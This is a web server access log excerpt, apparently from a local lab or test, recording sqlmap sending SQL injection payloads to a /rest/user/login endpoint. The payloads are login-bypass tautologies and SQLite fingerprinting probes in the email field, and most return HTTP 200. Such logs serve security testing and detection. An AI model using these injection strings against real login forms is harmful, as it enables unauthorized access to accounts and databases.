+172.18.0.1 - - [11/Dec/2026:10:03:18 +0000] "POST /rest/user/login HTTP/1.1" 200 784 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22-1751' OR 54=54-- Nvui\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:03:18 +0000] "POST /rest/user/login HTTP/1.1" 500 682 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22-2050' OR 95 54-- TAvG\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:03:19 +0000] "POST /rest/user/login HTTP/1.1" 200 784 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22-1118' OR (6682)=6682-- jzXK\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:03:20 +0000] "POST /rest/user/login HTTP/1.1" 200 784 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22-3247' OR 6683>6682-- Vcjt\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:03:22 +0000] "POST /rest/user/login HTTP/1.1" 200 784 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22-6039' OR LAST_INSERT_ROWID()=LAST_INSERT_ROWID()-- ihap\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:03:22 +0000] "POST /rest/user/login HTTP/1.1" 200 784 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22-1276' OR SQLITE_VERSION()=SQLITE_VERSION()-- ZhGn\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:03:23 +0000] "POST /rest/user/login HTTP/1.1" 200 784 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22-9541' OR RANDOMBLOB(-1) IS NOT NULL-- XsUW\x22,\x22password\x22:\x22a\x22}"
